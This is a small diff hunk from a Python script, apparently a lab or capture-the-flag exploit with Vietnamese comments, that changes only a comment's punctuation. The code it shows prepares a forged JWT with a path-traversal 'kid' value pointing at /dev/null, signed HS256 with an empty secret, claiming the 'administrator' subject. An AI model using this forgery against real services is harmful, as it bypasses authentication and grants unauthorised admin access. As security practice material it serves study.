@@ -137,7 +137,7 @@ def main():
     print(f"    Payload: {payload}")
     print(f"    Sig    : {signature}")
 
-    # STEP 3: Dựng JWT giả — kid traversal tới /dev/null, ký HS256 với secret rỗng ""
+    # STEP 3: Dựng JWT giả - kid traversal tới /dev/null, ký HS256 với secret rỗng ""
     print("\n[*] STEP 3: Dựng JWT với kid path traversal + sub='administrator'")
     forged_header = {
         "kid": "../../../../../../../dev/null",
